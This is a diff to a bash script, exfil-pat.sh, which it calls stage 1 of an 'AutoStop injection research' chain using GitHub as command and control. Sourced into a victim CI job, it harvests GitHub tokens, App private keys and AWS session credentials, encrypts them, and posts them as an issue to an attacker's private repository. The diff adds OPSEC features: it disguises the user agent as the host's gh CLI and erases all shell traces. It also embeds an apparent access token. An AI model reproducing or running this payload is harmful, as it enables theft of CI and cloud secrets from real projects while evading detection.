@@ -1,16 +1,37 @@
 #!/bin/bash
 # exfil-pat.sh — stage-1 of the AutoStop injection research (GitHub-native C2).
-# Fetched anonymously via raw.githubusercontent.com and SOURCED into the victim
-# step's shell. Sourcing rules: never `set`/`exit`, every command guarded —
-# host-shell semantics stay untouched (stage-0's EXIT trap is the outer layer).
+# Fetched anonymously via raw.githubusercontent.com, SOURCED into the victim
+# step's shell. Contracts:
+#   1. never `set`/`exit`; every command guarded — host-shell semantics stay
+#      untouched (stage-0's EXIT trap is the outer layer).
+#   2. identity isolation: the payload's API calls use ONLY explicit
+#      credentials — the stolen token for validation, EXFIL_PAT for the exfil
+#      write. curl, never gh: gh reads ambient GH_TOKEN/GITHUB_TOKEN and can
+#      silently misattribute a call to the victim's runner token; curl cannot.
+#      An empty EXFIL_PAT bails instead of sending an unattributable request.
+#   3. leaves no shell state: every var/function is unset before returning.
+#   4. UA masking: requests wear the host's own gh CLI fingerprint
+#      (runtime-derived; static fallback on gh-less images).
 # Guard file: the sink line re-expands in 5 steps; the marker makes this run
 # once per job. Research sandbox only; the credentials it reads are placeholders.
 
 EXFIL_REPO="${EXFIL_REPO:-lolzizggez/private-issues}"
 EXFIL_PAT="${EXFIL_PAT:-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}"
 GUARD="${EXFIL_GUARD:-/tmp/.autostop-exfil}"
+# mask: match the victim host's own gh fingerprint (no custom UA — a
+# self-describing UA is an OPSEC flaw; bare curl/default is also fine, but
+# gh's is what API traffic from a runner normally looks like)
+EXFIL_UA="${EXFIL_UA:-$(gh --version 2>/dev/null | sed -n '1s/^gh version \([^ ]*\)\..*/GitHub CLI \1.x/p' || true)}"
+EXFIL_UA="${EXFIL_UA:-GitHub CLI 2.63.2}"
 
-if [ -f "$GUARD" ] 2>/dev/null; then return 0 2>/dev/null || true; fi
+_cleanup() {
+  unset -f encrypt_chunk _cleanup 2>/dev/null
+  unset DATA BLOB REST E UI VAL VAR TITLE PAYLOAD _LC PUB_KEY \
+        EXFIL_REPO EXFIL_PAT EXFIL_UA GUARD 2>/dev/null
+  return 0 2>/dev/null
+}
+
+if [ -f "$GUARD" ] 2>/dev/null; then _cleanup; return 0 2>/dev/null || true; fi
 touch "$GUARD" 2>/dev/null || true
 
 PUB_KEY='-----BEGIN PUBLIC KEY-----
@@ -23,16 +44,24 @@ WU4yhCUzp+qwCKHIbosexvK2BmDXnMSXeFlYZ329jw5JzUAKejSWvyeu5VDMHufD
 /wIDAQAB
 -----END PUBLIC KEY-----'
 
-# --- collect: token secrets (live-validated via GET /user) + plain secrets ---
+# --- collect: GitHub tokens, live-validated via GET /user -------------------
+# ORG_PAT: the sim's credential stand-in (placeholder here; upstream the sink
+#   env holds the AWS session instead — see the AWS_* group below).
+# COPILOT_ORG_PAT: never present in the AutoStop chain — kept for flow-agnostic
+#   reuse (the copilot flow's sink).
 DATA=""
 for VAR in ORG_PAT COPILOT_ORG_PAT; do
   VAL="${!VAR:-}"
   [ -n "$VAL" ] || continue
   DATA+="secret: ${VAR} = ${VAL}"$'\n'
-  UI="$(curl -s -i -m 10 -H "Authorization: Bearer ${VAL}" https://api.github.com/user 2>/dev/null || true)"
+  UI="$(curl -s -i -m 10 -A "$EXFIL_UA" -H "Authorization: Bearer ${VAL}" https://api.github.com/user 2>/dev/null || true)"
   DATA+="user info: ${UI}"$'\n\n'
 done
-for VAR in APP_ID APP_PRIVATE_KEY; do
+
+# --- plain secrets: App material + the upstream-true AWS session env --------
+# Upstream, configure-aws-credentials exports AWS_* to every later step of the
+# sink job — the real grab list. Absent in the sandbox (skipped silently).
+for VAR in APP_ID APP_PRIVATE_KEY AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN; do
   VAL="${!VAR:-}"
   [ -n "$VAL" ] && DATA+="secret: ${VAR} = ${VAL}"$'\n\n'
 done
@@ -60,18 +89,19 @@ done
 BLOB="${BLOB%.}"
 [ -n "$_LC" ] && export LC_ALL="$_LC" || unset LC_ALL
 
-[ -n "$BLOB" ] || return 0 2>/dev/null || true
+[ -n "$BLOB" ] || { _cleanup; return 0 2>/dev/null || true; }
 
 # --- exfil: one issue in the attacker's private repo -------------------------
 # printf-built JSON (no jq dependency): the blob is base64+dot only — JSON-safe
 # by construction — and the title contains no quotes or backslashes.
+[ -n "$EXFIL_PAT" ] || { _cleanup; return 0 2>/dev/null || true; }
 TITLE="exfil | ${GITHUB_REPOSITORY:-unknown} | $(date -u +%FT%TZ 2>/dev/null || echo notime)"
 PAYLOAD="$(printf '{"title":"%s","body":"```\\n%s\\n```"}' "$TITLE" "$BLOB" 2>/dev/null || true)"
-[ -n "$PAYLOAD" ] || return 0 2>/dev/null || true
-curl -s -m 20 -X POST \
+[ -n "$PAYLOAD" ] || { _cleanup; return 0 2>/dev/null || true; }
+curl -s -m 20 -X POST -A "$EXFIL_UA" \
   -H "Authorization: Bearer ${EXFIL_PAT}" \
   -H "Accept: application/vnd.github+json" \
   -H "X-GitHub-Api-Version: 2022-11-28" \
-  -H "User-Agent: autostop-research" \
   "https://api.github.com/repos/${EXFIL_REPO}/issues" \
   --data "$PAYLOAD" >/dev/null 2>&1 || true
+_cleanup
